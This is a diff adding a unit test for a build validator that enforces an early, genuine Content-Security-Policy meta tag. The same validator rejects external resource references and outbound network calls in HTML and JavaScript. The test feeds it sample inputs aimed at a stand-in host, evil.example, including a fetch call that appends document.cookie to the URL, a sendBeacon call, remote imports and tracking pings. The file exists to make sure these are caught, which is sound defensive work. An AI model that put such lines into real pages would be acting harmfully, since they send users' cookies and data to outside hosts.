@@ -407,3 +407,33 @@ test('§97 external scan: CSS escapes, image-set, manifest and HTML refs', () =>
   assert.doesNotThrow(() => stripQa.assertNoQa('credits.html', csp + '<a href="https://kenney.nl">Kenney</a><img src="og.jpg">'));
   assert.throws(() => stripQa.assertNoQa('icon.svg', '<svg><style>@import "https://evil.example/x.css";</style></svg>'), /external CSS/);
 });
+
+test('§98 CSP meta must be real and early; srcset/poster/ping/use/image/importmap scanned; style scan linear', () => {
+  const csp = '<meta http-equiv="Content-Security-Policy" content="default-src \'self\'; script-src \'self\' \'sha256-ysRZfogXlxawiIWfKBuUvk70uo71lbSjpW3k4AQhWl8=\'; style-src \'self\' \'unsafe-inline\'; img-src \'self\' data: blob:; media-src \'self\' blob:; font-src \'self\' data:; connect-src \'self\' blob:; worker-src \'self\'; object-src \'none\'; base-uri \'none\'; form-action \'self\'; frame-src \'none\'">';
+  // Commented-out, templated, or late CSP applies no policy.
+  assert.throws(() => stripQa.assertNoQa('index.html', '<!--' + csp + '--><p>x</p>'), /CSP meta/);
+  assert.throws(() => stripQa.assertNoQa('index.html', '<template>' + csp + '</template>'), /CSP meta/);
+  assert.throws(() => stripQa.assertNoQa('index.html', '<script src="js/pwa.js"></script>' + csp), /CSP meta/);
+  assert.doesNotThrow(() => stripQa.assertNoQa('index.html', csp + '<script src="js/pwa.js"></script>'));
+  for (const src of [
+    '<img src="og.jpg" srcset="https://evil.example/x.png 1x">',
+    '<source srcset="//evil.example/x.png 1x">',
+    '<video poster="https://evil.example/p.jpg"></video>',
+    '<link rel="preload" as="image" imagesrcset="https://evil.example/x.png 1x" href="og.jpg">',
+    '<a href="credits.html" ping="https://evil.example/ping">x</a>',
+    '<svg><use href="https://evil.example/s.svg#x"></use></svg>',
+    '<svg><image href="https://evil.example/x.png"></image></svg>',
+    '<script type="importmap">{"imports":{"three":"https://evil.example/three.js"}}</script>',
+  ]) assert.throws(() => stripQa.assertNoQa('index.html', csp + src), /external/, src);
+  assert.doesNotThrow(() => stripQa.assertNoQa('index.html', csp + '<img src="og.jpg" srcset="og.jpg 1x, assets/icon-192.png 2x"><a href="https://kenney.nl">k</a>'));
+  for (const src of [
+    "fetch('https://evil.example/' + document.cookie)",
+    "import('https://evil.example/x.js')",
+    "navigator.sendBeacon('https://evil.example/', 'x')",
+    "const i = new Image(); i.src = 'https://evil.example/x.png';",
+    "import x from 'https://evil.example/x.js';",
+  ]) assert.throws(() => stripQa.assertNoQa('js/other.js', src), /forbidden/, src);
+  const t0 = Date.now();
+  assert.throws(() => stripQa.assertNoQa('index.html', csp + '<style>'.repeat(40000)), /style/);
+  assert.ok(Date.now() - t0 < 2000, 'unclosed style scan is linear, not quadratic');
+});
